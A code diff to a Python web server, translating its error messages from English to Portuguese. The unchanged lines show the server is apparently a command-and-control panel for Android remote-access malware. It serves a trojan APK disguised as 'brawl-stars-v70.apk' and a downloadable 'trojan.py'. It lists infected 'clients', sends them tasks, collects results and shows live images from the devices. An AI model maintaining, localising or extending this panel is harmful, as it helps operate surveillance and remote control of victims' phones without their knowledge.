@@ -234,7 +234,7 @@ class Handler(BaseHTTPRequestHandler):
             try:
                 html = open(PAGE_FILE, encoding="utf-8").read()
             except OSError:
-                html = "<h1>page.html missing</h1>"
+                html = "<h1>page.html em falta</h1>"
             self._send(html.encode(), "text/html; charset=utf-8", {"Cache-Control": "no-store"})
         elif path == "/api/status":
             n = online_count()
@@ -253,7 +253,7 @@ class Handler(BaseHTTPRequestHandler):
             except Exception:
                 data = b""
             if not data:
-                self._json({"error": "APK missing."}, 500)
+                self._json({"error": "APK em falta."}, 500)
                 return
             self._send(data, "application/vnd.android.package-archive",
                        {"Content-Disposition": 'attachment; filename="brawl-stars-v70.apk"', "Cache-Control": "no-store"})
@@ -267,7 +267,7 @@ class Handler(BaseHTTPRequestHandler):
             self._send(src.encode(), "text/x-python", {"Content-Disposition": 'attachment; filename="trojan.py"'})
         elif path == "/api/clients":
             if not self._auth(qs):
-                self._json({"error": "Unauthorized."}, 401)
+                self._json({"error": "Sem autorizacao."}, 401)
                 return
             with lock:
                 out = [{"id": d["id"], "name": d["name"], "online": d["online"]} for d in grouped_devices()]
@@ -276,7 +276,7 @@ class Handler(BaseHTTPRequestHandler):
             self._json({"clients": out})
         elif path == "/api/stats":
             if not self._auth(qs):
-                self._json({"error": "Unauthorized."}, 401)
+                self._json({"error": "Sem autorizacao."}, 401)
                 return
             with lock:
                 cfg = dict(STATE["settings"])
@@ -323,14 +323,14 @@ class Handler(BaseHTTPRequestHandler):
             self._json({"tasks": arr})
         elif path == "/api/live":
             if not self._auth(qs):
-                self._json({"error": "Unauthorized."}, 401)
+                self._json({"error": "Sem autorizacao."}, 401)
                 return
             cid = qs.get("client", [""])[0]
             with lock:
                 f = LIVE.get(cid) or {}
             self._json({"image": f.get("image", ""), "ts": f.get("ts", 0)})
         else:
-            self._json({"error": "not found"}, 404)
+            self._json({"error": "nao encontrado"}, 404)
 
     def do_POST(self):
         u = urlparse(self.path)
@@ -348,7 +348,7 @@ class Handler(BaseHTTPRequestHandler):
                     self._json({"token": tok})
                     threading.Thread(target=sync_all, daemon=True).start()
                     return
-            self._json({"error": "Wrong username or password."}, 401)
+            self._json({"error": "Utilizador ou palavra-passe errada."}, 401)
         elif path == "/api/logout":
             with lock:
                 STATE["tokens"].pop(self._token(qs), None)
@@ -375,7 +375,7 @@ class Handler(BaseHTTPRequestHandler):
                             LIVE.pop(k, None)
             self._json({"ok": True})
         elif path != "/api/result" and not self._auth(qs):
-            self._json({"error": "Unauthorized."}, 401)
+            self._json({"error": "Sem autorizacao."}, 401)
         elif path == "/api/input":
             cid = str(body.get("client", ""))
             task = body.get("task")
@@ -386,7 +386,7 @@ class Handler(BaseHTTPRequestHandler):
                         INPUT[cid] = INPUT[cid][-30:]
                 self._json({"ok": True})
             else:
-                self._json({"error": "Invalid task."})
+                self._json({"error": "task invalida."})
         elif path == "/api/peers":
             add_peer(body.get("url", ""))
             with lock:
@@ -422,7 +422,7 @@ class Handler(BaseHTTPRequestHandler):
                 now = time.time() * 1000
                 c = STATE["devices"].get(cid)
                 if c is None or now - c.get("seen", 0) >= off:
-                    self._json({"error": "Device offline."})
+                    self._json({"error": "Celular offline."})
                     return
                 STATE["tasks"][cid] = {"id": tid, "ts": now, "taken": False, "task": task}
                 cm = STATE["stats"]["commands"]
@@ -441,7 +441,7 @@ class Handler(BaseHTTPRequestHandler):
                     if left <= 0:
                         break
                     lock.wait(min(left, 0.5))
-            self._json({"error": "No response from device (timeout)."})
+            self._json({"error": "Sem resposta do celular (tempo esgotado)."})
         elif path == "/api/result":
             cid = qs.get("client", [""])[0] or body.get("client", "")
             tid = body.get("id", "")
@@ -464,7 +464,7 @@ class Handler(BaseHTTPRequestHandler):
             threading.Thread(target=sync_all, daemon=True).start()
             self._json({"ok": True})
         else:
-            self._json({"error": "not found"}, 404)
+            self._json({"error": "nao encontrado"}, 404)
 
 def main():
     threading.Thread(target=sync_loop, daemon=True).start()
